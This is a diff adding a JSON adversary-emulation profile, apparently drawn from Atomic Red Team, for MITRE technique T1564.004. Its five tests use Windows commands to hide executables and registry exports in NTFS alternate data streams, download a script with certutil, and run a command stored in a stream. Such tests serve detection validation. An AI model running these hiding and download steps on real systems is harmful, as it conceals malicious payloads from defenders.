@@ -1,0 +1,59 @@
+{
+  "profile_id": "profile_t1564_004",
+  "name": "T1564.004: Hide Artifacts: NTFS File Attributes",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1564.004.",
+  "technique_ids": [
+    "T1564.004"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1564.004",
+      "technique_name": "Hide Artifacts: NTFS File Attributes",
+      "name": "Alternate Data Streams (ADS)",
+      "auto_generated_guid": "8822c3b0-d9f9-4daf-a043-49f4602364f4",
+      "executor": "command_prompt",
+      "command": "type C:\\temp\\evil.exe > \"C:\\Program Files (x86)\\TeamViewer\\TeamViewer12_Logfile.log:evil.exe\"\nextrac32 #{path}\\procexp.cab #{path}\\file.txt:procexp.exe\nfindstr /V /L W3AllLov3DonaldTrump #{path}\\procexp.exe > #{path}\\file.txt:procexp.exe\ncertutil.exe -urlcache -split -f https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1564.004/src/test.ps1 c:\\temp:ttt\nmakecab #{path}\\autoruns.exe #{path}\\cabtest.txt:autoruns.cab\nprint /D:#{path}\\file.txt:autoruns.exe #{path}\\Autoruns.exe\nreg export HKLM\\SOFTWARE\\Microsoft\\Evilreg #{path}\\file.txt:evilreg.reg\nregedit /E #{path}\\file.txt:regfile.reg HKEY_CURRENT_USER\\MyCustomRegKey\nexpand \\\\webdav\\folder\\file.bat #{path}\\file.txt:file.bat\nesentutl.exe /y #{path}\\autoruns.exe /d #{path}\\file.txt:autoruns.exe /o\n"
+    },
+    {
+      "technique_id": "T1564.004",
+      "technique_name": "Hide Artifacts: NTFS File Attributes",
+      "name": "Store file in Alternate Data Stream (ADS)",
+      "auto_generated_guid": "2ab75061-f5d5-4c1a-b666-ba2a50df5b02",
+      "executor": "powershell",
+      "command": "if (!(Test-Path C:\\Users\\Public\\Libraries\\yanki -PathType Container)) {\n    New-Item -ItemType Directory -Force -Path C:\\Users\\Public\\Libraries\\yanki\n    }\nStart-Process -FilePath \"$env:comspec\" -ArgumentList \"/c,type,#{payload_path},>,`\"#{ads_file_path}:#{ads_name}`\"\"\n"
+    },
+    {
+      "technique_id": "T1564.004",
+      "technique_name": "Hide Artifacts: NTFS File Attributes",
+      "name": "Create ADS command prompt",
+      "auto_generated_guid": "17e7637a-ddaf-4a82-8622-377e20de8fdb",
+      "executor": "command_prompt",
+      "command": "echo cmd /c echo \"Shell code execution.\"> #{file_name}:#{ads_filename}\nfor /f \"usebackq delims=?\" %i in (#{file_name}:#{ads_filename}) do %i\n"
+    },
+    {
+      "technique_id": "T1564.004",
+      "technique_name": "Hide Artifacts: NTFS File Attributes",
+      "name": "Create ADS PowerShell",
+      "auto_generated_guid": "0045ea16-ed3c-4d4c-a9ee-15e44d1560d1",
+      "executor": "powershell",
+      "command": "echo \"test\" > #{file_name} | set-content -path test.txt -stream #{ads_filename} -value \"test\"\nset-content -path #{file_name} -stream #{ads_filename} -value \"test2\"\nset-content -path . -stream #{ads_filename} -value \"test3\"\n"
+    },
+    {
+      "technique_id": "T1564.004",
+      "technique_name": "Hide Artifacts: NTFS File Attributes",
+      "name": "Create Hidden Directory via $index_allocation",
+      "auto_generated_guid": "3e6791e7-232c-481c-a680-a52f86b83fdf",
+      "executor": "command_prompt",
+      "command": "md #{folder_name}\necho too many secrets > #{folder_name}\\#{hidden_filename}\n"
+    }
+  ]
+}
